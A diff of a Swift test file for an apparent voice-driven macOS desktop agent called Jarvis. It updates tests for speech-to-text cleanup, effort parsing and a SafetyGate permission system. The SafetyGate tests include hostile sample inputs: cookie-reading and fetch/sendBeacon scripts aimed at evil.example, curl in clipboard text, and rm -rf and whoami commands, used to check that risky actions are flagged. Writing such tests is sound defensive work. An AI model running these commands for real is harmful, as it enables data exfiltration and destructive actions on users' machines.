@@ -264,7 +264,7 @@ final class JarvisTests: XCTestCase {
         let taintedSeek = SafetyGate.evaluateRisk(for: step(op: "cdp_eval", script: "document.querySelector('video').currentTime = 3600"), webTainted: true)
         XCTAssertNotNil(taintedSeek)
         XCTAssertEqual(taintedSeek?.hardBlocked, false)
-        XCTAssertEqual(taintedSeek?.allowSessionRemember, false)
+        XCTAssertEqual(taintedSeek?.canAlwaysAllow, false)
         XCTAssertNil(SafetyGate.evaluateRisk(for: step(op: "cdp_eval", script: "document.querySelector('video').currentTime = 3600"), webTainted: false))
 
         // Normal YouTube search on www.youtube.com matches allowed youtube.com silently, while base64 exfil URL is still gated
@@ -527,9 +527,10 @@ final class JarvisTests: XCTestCase {
         XCTAssertEqual(ReasoningEffortLevel.lowest.openAIValue(modelID: "gpt-6.1-sol", tier: .fast), "low")
         XCTAssertEqual(ReasoningEffortLevel.max.openAIValue(modelID: "gpt-6-luna", tier: .fast), "high")
 
+        // Spoken effort lands on Fast, Balanced or Thorough (Lowest, Medium, High), the only three levels.
         XCTAssertEqual(
             JarvisOrchestrator.parseEffortVoiceCommand("change your reasoning level to extra high", current: .lowest),
-            .max
+            .high
         )
         XCTAssertEqual(
             JarvisOrchestrator.parseEffortVoiceCommand("set effort to lowest", current: .high),
@@ -539,14 +540,17 @@ final class JarvisTests: XCTestCase {
             JarvisOrchestrator.parseEffortVoiceCommand("switch thinking to medium", current: .lowest),
             .medium
         )
+        XCTAssertEqual(JarvisOrchestrator.parseEffortVoiceCommand("thorough effort", current: .lowest), .high)
+        XCTAssertEqual(JarvisOrchestrator.parseEffortVoiceCommand("low effort", current: .high), .lowest)
         XCTAssertEqual(
             JarvisOrchestrator.parseEffortVoiceCommand("increase reasoning", current: .lowest),
-            .low
+            .medium
         )
         XCTAssertEqual(
             JarvisOrchestrator.parseEffortVoiceCommand("decrease effort", current: .high),
             .medium
         )
+        XCTAssertEqual(JarvisOrchestrator.parseEffortVoiceCommand("increase reasoning", current: .high), .high, "stops at Thorough")
 
         let oaJSON = """
         {
@@ -738,7 +742,7 @@ final class JarvisTests: XCTestCase {
 
         // 3. Lean system prompt is concise, includes the 1-line voice STT rule, and exposes new tools in schema
         XCTAssertLessThan(JarvisPrompts.systemPrompt.count, 2500)
-        XCTAssertTrue(JarvisPrompts.systemPrompt.contains("Commands come from live voice STT: silently infer obvious phonetic mishearings from screen context."))
+        XCTAssertTrue(JarvisPrompts.systemPrompt.contains("Commands are STT: nonsense words mean the closest-sounding thing, usually onscreen; ask if tied."))
         let props = try XCTUnwrap(JarvisPrompts.executeBatchJSONSchema["properties"] as? [String: Any])
         let actionsProp = try XCTUnwrap(props["actions"] as? [String: Any])
         let itemsProp = try XCTUnwrap(actionsProp["items"] as? [String: Any])
@@ -793,57 +797,34 @@ final class JarvisTests: XCTestCase {
         XCTAssertEqual(Array(wav[24..<28]), [0xC0, 0x5D, 0x00, 0x00])
     }
 
-    func testCloudSTTClientMultipartWAVAndParsing() {
-        XCTAssertEqual(STTProviderMode.openAI.modelID, "gpt-4o-mini-transcribe")
-        XCTAssertNil(STTProviderMode.appleLocal.modelID)
-
+    func testTranscriptWAVAndCleanup() {
         // Verify 16 kHz mono 16-bit WAV header (16000 = 0x00003E80)
         let samples = [Int16](repeating: 1200, count: 320)
-        let wav = CloudSTTClient.wrapPCM16kMonoInWAV(samples)
+        let wav = TranscriptHelpers.wrapPCM16kMonoInWAV(samples)
         XCTAssertEqual(wav.count, 44 + 640)
         XCTAssertEqual(String(decoding: wav[0..<4], as: UTF8.self), "RIFF")
         XCTAssertEqual(Array(wav[24..<28]), [0x80, 0x3E, 0x00, 0x00])
 
-        let multipart = CloudSTTClient.buildMultipartBody(
-            wavData: wav,
-            model: "gpt-4o-mini-transcribe",
-            language: "en",
-            prompt: "Voice command for jarvis.",
-            boundary: "TestBoundary123"
-        )
-        let bodyStr = String(decoding: multipart, as: UTF8.self)
-        XCTAssertTrue(bodyStr.contains("name=\"model\"\r\n\r\ngpt-4o-mini-transcribe"))
-        XCTAssertTrue(bodyStr.contains("filename=\"command.wav\""))
-        XCTAssertTrue(bodyStr.contains("--TestBoundary123--"))
-
-        // Parse real transcript & filter silence hallucinations
-        let goodJSON = #"{"text": "Jarvis, open Alex Hormozi's YouTube channel"}"#.data(using: .utf8)!
-        let parsed = CloudSTTClient.parseTranscriptionResponse(goodJSON)
-        XCTAssertEqual(parsed, "Jarvis, open Alex Hormozi's YouTube channel")
         XCTAssertEqual(
-            CloudSTTClient.cleanCloudTranscript(parsed!, wakeWord: "jarvis", capturedViaWakeWord: true),
+            TranscriptHelpers.cleanRefinedTranscript("Jarvis, open Alex Hormozi's YouTube channel", wakeWord: "jarvis", capturedViaWakeWord: true),
             "open Alex Hormozi's YouTube channel"
         )
         // Leading wake word stripped even in open-session; bare wake word returns empty
         XCTAssertEqual(
-            CloudSTTClient.cleanCloudTranscript("Jarvis, open YouTube.", wakeWord: "jarvis", capturedViaWakeWord: false),
+            TranscriptHelpers.cleanRefinedTranscript("Jarvis, open YouTube.", wakeWord: "jarvis", capturedViaWakeWord: false),
             "open YouTube"
         )
         XCTAssertEqual(
-            CloudSTTClient.cleanCloudTranscript("Jarvis.", wakeWord: "jarvis", capturedViaWakeWord: true),
+            TranscriptHelpers.cleanRefinedTranscript("Jarvis.", wakeWord: "jarvis", capturedViaWakeWord: true),
             ""
         )
-        XCTAssertNil(CloudSTTClient.parseTranscriptionResponse(#"{"text": "Thank you."}"#.data(using: .utf8)!))
     }
 
     func testParakeetSTTModesAndPCM16Normalization() {
-        XCTAssertEqual(STTProviderMode.allCases.map(\.rawValue), ["apple", "earlybird", "parakeet", "openai", "groq"])
+        // The cloud engines (OpenAI, Groq) are gone: speech stays on this Mac.
+        XCTAssertEqual(STTProviderMode.allCases.map(\.rawValue), ["apple", "earlybird", "parakeet"])
         XCTAssertEqual(STTProviderMode.earlybird.shortLabel, "Earlybird")
-        XCTAssertNil(STTProviderMode.earlybird.endpointURL)
-        XCTAssertNil(STTProviderMode.earlybird.modelID)
         XCTAssertEqual(STTProviderMode.parakeet.shortLabel, "Parakeet")
-        XCTAssertNil(STTProviderMode.parakeet.endpointURL)
-        XCTAssertNil(STTProviderMode.parakeet.modelID)
 
         // Short command (< 1.15s) pads cleanly to minSampleCount so Parakeet TDT never rejects crisp commands
         let shortPCM: [Int16] = [Int16.max, Int16.min, 16384, -16384, 0]
@@ -867,20 +848,19 @@ final class JarvisTests: XCTestCase {
 
         XCTAssertTrue(ParakeetLocalSTT.pcm16ToFloat([]).isEmpty)
 
-        // Quiet desk-distance speech (~0.012 RMS) gets peak-safe Auto-Gain boost (~10x) without clipping,
-        // while near-silence noise floor stays untouched!
+        // Quiet desk-distance speech reaches Parakeet as recorded: no gain control (the speech tests, the gain
+        // control cost up to a point of word error rate), as in the owner's dictation recipe.
         let quietVoice = [Int16](repeating: 400, count: 4_000) // ~0.0122 RMS
-        let boosted = ParakeetLocalSTT.pcm16ToFloat(quietVoice, minSampleCount: 4_000, trailingSilenceSamples: 0)
-        XCTAssertGreaterThan(boosted[0], 0.10)
-        XCTAssertLessThanOrEqual(boosted[0], 0.88)
+        let unchanged = ParakeetLocalSTT.pcm16ToFloat(quietVoice, minSampleCount: 4_000, trailingSilenceSamples: 0)
+        XCTAssertEqual(unchanged[0], Float(400) / 32768.0, accuracy: 0.0001)
 
         let deadSilence = [Int16](repeating: 15, count: 4_000) // ~0.00046 RMS
         let unboosted = ParakeetLocalSTT.pcm16ToFloat(deadSilence, minSampleCount: 4_000, trailingSilenceSamples: 0)
         XCTAssertEqual(unboosted[0], Float(15) / 32768.0, accuracy: 0.0001)
 
-        let cloudBoosted = CloudSTTClient.normalizePCM16kForSTT(quietVoice)
+        let cloudBoosted = TranscriptHelpers.normalizePCM16kForSTT(quietVoice)
         XCTAssertGreaterThan(cloudBoosted[0], 3_000)
-        XCTAssertEqual(CloudSTTClient.normalizePCM16kForSTT(deadSilence)[0], 15)
+        XCTAssertEqual(TranscriptHelpers.normalizePCM16kForSTT(deadSilence)[0], 15)
     }
 
     func testGeminiDecisionClientRequestsParsingAndPricing() throws {
@@ -897,7 +877,7 @@ final class JarvisTests: XCTestCase {
         XCTAssertEqual(textBody["input"] as? String, "Open YouTube")
 
         // 2. Multimodal audio bodies (both content-block and Gemini inlineData parts wire formats)
-        let dummyWAV = CloudSTTClient.wrapPCM16kMonoInWAV([Int16](repeating: 512, count: 64))
+        let dummyWAV = TranscriptHelpers.wrapPCM16kMonoInWAV([Int16](repeating: 512, count: 64))
         let blockBody = GeminiDecisionClient.buildAudioDecisionBody(
             contextText: "Transcript: pause listening",
             audioWAVData: dummyWAV,
@@ -997,15 +977,15 @@ final class JarvisTests: XCTestCase {
             .url("https://chess.com", label: "chess.com")
         )
         XCTAssertEqual(
-            CloudSTTClient.cleanCloudTranscript("drivers open chess dot com", wakeWord: "jarvis", capturedViaWakeWord: true),
+            TranscriptHelpers.cleanRefinedTranscript("drivers open chess dot com", wakeWord: "jarvis", capturedViaWakeWord: true),
             "open chess dot com"
         )
         XCTAssertEqual(
-            CloudSTTClient.cleanCloudTranscript("office open WhatsApp", wakeWord: "jarvis", capturedViaWakeWord: true),
+            TranscriptHelpers.cleanRefinedTranscript("office open WhatsApp", wakeWord: "jarvis", capturedViaWakeWord: true),
             "open WhatsApp"
         )
         XCTAssertEqual(
-            CloudSTTClient.cleanCloudTranscript("update drivers", wakeWord: "jarvis", capturedViaWakeWord: false),
+            TranscriptHelpers.cleanRefinedTranscript("update drivers", wakeWord: "jarvis", capturedViaWakeWord: false),
             "update drivers"
         )
 
@@ -1120,8 +1100,7 @@ final class JarvisTests: XCTestCase {
         XCTAssertFalse(tok.isStart(5))
         XCTAssertEqual(tok.decode([1, 3, 4, 5, 6, 2]), "open YouTube!")
 
-        // 7. Hybrid Earlybird -> Parakeet always refines non-trivial commands by default (fixing confident 4-bit errors),
-        //    still supports opt-in confidence gating (`alwaysRefineNonTrivial: false`), and skips trivial commands ONLY at >= 98%.
+        // 7. Earlybird -> the voice pack always hears every command again, whatever Earlybird's confidence.
         let confidentUpdate = EarlybirdUpdate(
             time: 1.2,
             text: "Jarvis click the subscribe button",
@@ -1140,7 +1119,8 @@ final class JarvisTests: XCTestCase {
             wakeWord: "jarvis",
             capturedViaWakeWord: true
         ))
-        XCTAssertFalse(EarlybirdLocalSTT.shouldRefineWithParakeet(
+        // No confidence lets Earlybird's text stand as the final command any more.
+        XCTAssertTrue(EarlybirdLocalSTT.shouldRefineWithParakeet(
             update: confidentUpdate,
             commandText: "click the subscribe button",
             wakeWord: "jarvis",
@@ -2033,7 +2013,7 @@ final class JarvisTests: XCTestCase {
             "if I say Jarvis open YouTube"
         )
         XCTAssertEqual(
-            CloudSTTClient.cleanCloudTranscript(
+            TranscriptHelpers.cleanRefinedTranscript(
                 "alright call you later Jarvis, open Spotify",
                 wakeWord: "jarvis",
                 capturedViaWakeWord: false
@@ -2041,7 +2021,7 @@ final class JarvisTests: XCTestCase {
             "open Spotify"
         )
         XCTAssertEqual(
-            CloudSTTClient.cleanCloudTranscript(
+            TranscriptHelpers.cleanRefinedTranscript(
                 "open the Jarvis folder",
                 wakeWord: "jarvis",
                 capturedViaWakeWord: false
@@ -2056,10 +2036,10 @@ final class JarvisTests: XCTestCase {
         XCTAssertFalse(SystemToolsEngine.tabURLMatchesHost("https://netflix.com/browse", targetHost: "x.com"))
         XCTAssertFalse(SystemToolsEngine.tabURLMatchesHost("https://not-x.com/", targetHost: "x.com"))
 
-        // B15: Distance-scaled glide mouse duration (short hops 12–22 ms, tiny <18 px instant)
+        // B15: Distance-scaled glide mouse duration (trimmed Pillar 4 floor 6 ms, tiny <18 px instant)
         XCTAssertEqual(InputInjector.scaledGlideDurationMs(distance: 10, maxDurationMs: 38), 0)
         let shortHop = InputInjector.scaledGlideDurationMs(distance: 60, maxDurationMs: 38)
-        XCTAssertGreaterThanOrEqual(shortHop, 12)
+        XCTAssertGreaterThanOrEqual(shortHop, 6)
         XCTAssertLessThanOrEqual(shortHop, 20)
         XCTAssertEqual(InputInjector.scaledGlideDurationMs(distance: 700, maxDurationMs: 38), 38)
     }
@@ -2175,7 +2155,7 @@ final class JarvisTests: XCTestCase {
         XCTAssertTrue(JarvisOrchestrator.shouldReadSelectionContext(for: "rewrite this to be shorter"))
         XCTAssertFalse(JarvisOrchestrator.shouldReadSelectionContext(for: "open Spotify"))
 
-        // 7. C7 + C6 + C11a: SafetyGate checks for `ax_menu`, `replace_selection`, `targetRect`, and sessionAllowKey
+        // 7. C7 + C6 + C11a: SafetyGate checks for `ax_menu`, `replace_selection`, `targetRect`, and alwaysAllowKey
         XCTAssertNil(SafetyGate.evaluateRisk(for: step(op: "ax_menu", target: "Export as PDF"), frontmostApp: "Preview"))
         let riskyMenu = SafetyGate.evaluateRisk(for: step(op: "ax_menu", target: "Delete Account"), frontmostApp: "Settings")
         XCTAssertNotNil(riskyMenu)
@@ -2195,7 +2175,7 @@ final class JarvisTests: XCTestCase {
         let spotted = riskyMenu?.withTargetRect(CGRect(x: 100, y: 40, width: 120, height: 24))
         XCTAssertEqual(spotted?.targetRect, CGRect(x: 100, y: 40, width: 120, height: 24))
         if let riskyMenu {
-            XCTAssertFalse(SafetyGate.sessionAllowKey(for: riskyMenu).isEmpty)
+            XCTAssertFalse(SafetyGate.alwaysAllowKey(for: riskyMenu).isEmpty)
         }
 
         // 8. C16a: Fixed 1-word Status Pill labeler (never echoes spoken transcripts or arbitrary targets)
@@ -2363,7 +2343,7 @@ final class JarvisTests: XCTestCase {
             "open YouTube"
         )
         XCTAssertEqual(
-            CloudSTTClient.cleanCloudTranscript("Elinor, open YouTube", wakeWord: "Eleanor", capturedViaWakeWord: true),
+            TranscriptHelpers.cleanRefinedTranscript("Elinor, open YouTube", wakeWord: "Eleanor", capturedViaWakeWord: true),
             "open YouTube"
         )
         XCTAssertTrue(WakeAndSTTManager.isDirectSleepCommand("stop listening elinor", wakeWord: "Eleanor"))
@@ -2475,7 +2455,7 @@ final class JarvisTests: XCTestCase {
         XCTAssertTrue(JarvisOrchestrator.shouldPublishStreamingSay("Which Alfred do you mean?"))
         XCTAssertTrue(JarvisOrchestrator.shouldPublishStreamingSay("Skydive is OpenAI's native macOS desktop agent that responds to voice."))
 
-        // 3. Adaptive screenshot resolution: 1024 for routine turns, 1280 for annotate/retry/zoom/IDE apps
+        // 3. Adaptive screenshot resolution: 1280 direct ring-buffer capture (avoiding blurry 1280->1024 double-downscale)
         XCTAssertEqual(
             JarvisOrchestrator.recommendedScreenshotMaxWidth(
                 command: "open the latest video",
@@ -2484,7 +2464,7 @@ final class JarvisTests: XCTestCase {
                 hasRetinaCrop: false,
                 isWindowCrop: false
             ),
-            1024
+            1280
         )
         XCTAssertEqual(
             JarvisOrchestrator.recommendedScreenshotMaxWidth(
@@ -2572,24 +2552,24 @@ final class JarvisTests: XCTestCase {
         XCTAssertFalse(SystemToolsEngine.tabURLMatchesHost("https://aws.amazon.com/", targetHost: "amazon.com"))
         XCTAssertFalse(SystemToolsEngine.tabURLMatchesHost("https://docs.github.com/", targetHost: "github.com"))
 
-        // 4. SafetyGate: no "This session" for applescript/shell/cdp_eval/Terminal/webTainted, bundle path & raw JS bypass checks
+        // 4. SafetyGate: no "Always allow" for clicks/applescript/shell/cdp_eval/Terminal/webTainted, bundle path & raw JS bypass checks
         let asRisk = try XCTUnwrap(SafetyGate.evaluateRisk(for: step(op: "applescript", script: "do shell script \"whoami\""), webTainted: false))
         let shRisk = try XCTUnwrap(SafetyGate.evaluateRisk(for: step(op: "shell", command: "mkdir /tmp/x"), webTainted: false))
         let termTypeRisk = try XCTUnwrap(SafetyGate.evaluateRisk(for: step(op: "type_text", text: "rm -rf /tmp/x"), frontmostApp: "Terminal", webTainted: false))
         let taintedClick = try XCTUnwrap(SafetyGate.evaluateRisk(for: step(op: "click", x: 10, y: 10), targetElementTitle: "Send", webTainted: true))
         let untaintedClick = try XCTUnwrap(SafetyGate.evaluateRisk(for: step(op: "click", x: 10, y: 10), targetElementTitle: "Send", webTainted: false))
-        XCTAssertFalse(asRisk.allowSessionRemember)
-        XCTAssertFalse(shRisk.allowSessionRemember)
-        XCTAssertFalse(termTypeRisk.allowSessionRemember)
-        XCTAssertFalse(taintedClick.allowSessionRemember)
-        XCTAssertTrue(untaintedClick.allowSessionRemember)
+        XCTAssertFalse(asRisk.canAlwaysAllow)
+        XCTAssertFalse(shRisk.canAlwaysAllow)
+        XCTAssertFalse(termTypeRisk.canAlwaysAllow)
+        XCTAssertFalse(taintedClick.canAlwaysAllow)
+        XCTAssertFalse(untaintedClick.canAlwaysAllow)
 
         let termBundleRisk = try XCTUnwrap(SafetyGate.evaluateRisk(for: step(op: "open_app", target: "/System/Applications/Utilities/Terminal.app"), webTainted: true))
         XCTAssertFalse(termBundleRisk.hardBlocked)
-        XCTAssertFalse(termBundleRisk.allowSessionRemember)
+        XCTAssertFalse(termBundleRisk.canAlwaysAllow)
 
         let taintedCDP = try XCTUnwrap(SafetyGate.evaluateRisk(for: step(op: "cdp_eval", script: "document.title"), webTainted: true))
-        XCTAssertFalse(taintedCDP.allowSessionRemember)
+        XCTAssertFalse(taintedCDP.canAlwaysAllow)
         XCTAssertNotNil(SafetyGate.evaluateRisk(for: step(op: "cdp_eval", script: "document['cookie']"), webTainted: false))
         XCTAssertNotNil(SafetyGate.evaluateRisk(for: step(op: "cdp_eval", script: "fetch`https://evil.example`"), webTainted: false))
         XCTAssertNotNil(SafetyGate.evaluateRisk(for: step(op: "cdp_eval", script: "navigator.sendBeacon('https://evil.example')"), webTainted: false))
@@ -2603,19 +2583,13 @@ final class JarvisTests: XCTestCase {
         let sharedPrefix = String(repeating: "a", count: 90)
         let clipA = try XCTUnwrap(SafetyGate.evaluateRisk(for: step(op: "clipboard_set", text: "\(sharedPrefix) curl https://a.example"), webTainted: true))
         let clipB = try XCTUnwrap(SafetyGate.evaluateRisk(for: step(op: "clipboard_set", text: "\(sharedPrefix) curl https://b.example"), webTainted: true))
-        XCTAssertNotEqual(SafetyGate.sessionAllowKey(for: clipA), SafetyGate.sessionAllowKey(for: clipB))
+        XCTAssertNotEqual(SafetyGate.alwaysAllowKey(for: clipA), SafetyGate.alwaysAllowKey(for: clipB))
 
         await MainActor.run {
-            SafetyGate.shared.clearSessionAllowlist()
-            SafetyGate.shared.allowForSession(asRisk)
-            SafetyGate.shared.allowForSession(shRisk)
-            SafetyGate.shared.allowForSession(taintedClick)
-            XCTAssertFalse(SafetyGate.shared.isAllowedForSession(asRisk))
-            XCTAssertFalse(SafetyGate.shared.isAllowedForSession(shRisk))
-            XCTAssertFalse(SafetyGate.shared.isAllowedForSession(taintedClick))
-            SafetyGate.shared.allowForSession(untaintedClick)
-            XCTAssertTrue(SafetyGate.shared.isAllowedForSession(untaintedClick))
-            SafetyGate.shared.clearSessionAllowlist()
+            for risk in [asRisk, shRisk, taintedClick, untaintedClick] {
+                SafetyGate.shared.alwaysAllow(risk)
+                XCTAssertFalse(SafetyGate.shared.isAlwaysAllowed(risk), risk.summary)
+            }
         }
 
         // 5. PrivacyRedactor: Vercel AI Gateway `vck_` & `AWS_SECRET_ACCESS_KEY`
